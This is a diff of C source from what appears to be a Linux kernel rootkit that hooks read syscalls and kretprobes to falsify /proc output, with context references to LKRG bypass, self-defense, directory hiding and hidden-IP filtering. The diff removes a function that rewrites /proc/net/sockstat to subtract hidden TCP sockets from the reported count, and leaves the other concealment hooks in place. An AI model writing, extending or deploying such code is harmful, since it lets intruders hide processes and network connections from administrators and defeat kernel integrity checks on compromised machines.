@@ -5,7 +5,6 @@
 #include "../include/selfdefense.h"
 #include "../include/hiding_directory_def.h"
 #include "../include/lkrg_bypass.h"
-#include "../include/hiding_tcp.h"
 
 extern char saved_ftrace_value[64];
 /* v8.5 (critic F4) */
@@ -999,16 +998,6 @@ static notrace bool is_proc_ns_last_pid_file(struct file *file)
     return name && strcmp(name, "ns_last_pid") == 0;
 }
 
-static notrace bool is_proc_sockstat_file(struct file *file)
-{
-    const char *name;
-
-    if (!is_procfs_file(file) || !file->f_path.dentry)
-        return false;
-    name = file->f_path.dentry->d_name.name;
-    return name && strcmp(name, "sockstat") == 0;
-}
-
 static notrace int nch_parse_uint(const char *p, const char *end)
 {
     int v = 0;
@@ -1155,71 +1144,6 @@ static notrace ssize_t filter_ns_last_pid_output(char __user *user_buf,
     kfree(buf);
     kfree(out);
     return len;
-}
-
-static notrace ssize_t filter_sockstat_output(char __user *user_buf,
-                                              ssize_t bytes_read)
-{
-    char *buf, *out, *p, *q;
-    ssize_t new_len;
-    int inuse, hidden, new_inuse;
-    size_t prefix, rest;
-
-    if (bytes_read <= 0 || !user_buf)
-        return bytes_read;
-    buf = kmalloc(bytes_read + 1, GFP_ATOMIC);
-    out = kmalloc(bytes_read + 1, GFP_ATOMIC);
-    if (!buf || !out) {
-        kfree(buf);
-        kfree(out);
-        return bytes_read;
-    }
-    if (copy_from_user(buf, user_buf, bytes_read)) {
-        kfree(buf);
-        kfree(out);
-        return bytes_read;
-    }
-    buf[bytes_read] = '\0';
-    p = strstr(buf, "TCP: inuse ");
-    if (!p) {
-        kfree(buf);
-        kfree(out);
-        return bytes_read;
-    }
-    p += 11;
-    q = p;
-    while (*q >= '0' && *q <= '9')
-        q++;
-    if (q == p) {
-        kfree(buf);
-        kfree(out);
-        return bytes_read;
-    }
-    inuse = nch_parse_uint(p, q);
-    hidden = nch_hidden_tcp_sock_count();
-    new_inuse = inuse - hidden;
-    if (new_inuse < 0)
-        new_inuse = 0;
-    prefix = (size_t)(p - buf);
-    memcpy(out, buf, prefix);
-    new_len = prefix + snprintf(out + prefix, bytes_read + 1 - prefix,
-                                "%d", new_inuse);
-    rest = (size_t)(bytes_read - (q - buf));
-    if (new_len <= 0 || new_len + (ssize_t)rest > bytes_read) {
-        kfree(buf);
-        kfree(out);
-        return bytes_read;
-    }
-    memcpy(out + new_len, q, rest);
-    new_len += rest;
-    if (copy_to_user(user_buf, out, new_len)) {
-        kfree(buf);
-        kfree(out);
-        return bytes_read;
-    }
-    kfree(buf);
-    kfree(out);
-    return new_len;
 }
 
 static notrace bool line_contains_hidden_ip(const char *line)
@@ -2352,13 +2276,6 @@ static notrace asmlinkage ssize_t hook_read(const struct pt_regs *regs) {
             return orig_res;
         return filter_loadavg_output(user_buf, orig_res);
     }
-    if (is_proc_sockstat_file(file)) {
-        orig_res = orig_read(regs);
-        fput(file);
-        if (orig_res <= 0)
-            return orig_res;
-        return filter_sockstat_output(user_buf, orig_res);
-    }
     if (is_proc_ns_last_pid_file(file)) {
         orig_res = orig_read(regs);
         fput(file);
@@ -2604,13 +2521,6 @@ static notrace asmlinkage ssize_t hook_read_ia32(const struct pt_regs *regs) {
         if (orig_res <= 0)
             return orig_res;
         return filter_loadavg_output(user_buf, orig_res);
-    }
-    if (is_proc_sockstat_file(file)) {
-        orig_res = orig_read_ia32(regs);
-        fput(file);
-        if (orig_res <= 0)
-            return orig_res;
-        return filter_sockstat_output(user_buf, orig_res);
     }
     if (is_proc_ns_last_pid_file(file)) {
         orig_res = orig_read_ia32(regs);
@@ -3485,13 +3395,6 @@ static int kret_read_ret(struct kretprobe_instance *ri,
     }
     if (is_proc_loadavg_file(file)) {
         new_len = filter_loadavg_output(d->buf, ret);
-        fput(file);
-        if (new_len >= 0 && new_len != ret)
-            regs->ax = new_len;
-        return 0;
-    }
-    if (is_proc_sockstat_file(file)) {
-        new_len = filter_sockstat_output(d->buf, ret);
         fput(file);
         if (new_len >= 0 && new_len != ret)
             regs->ax = new_len;
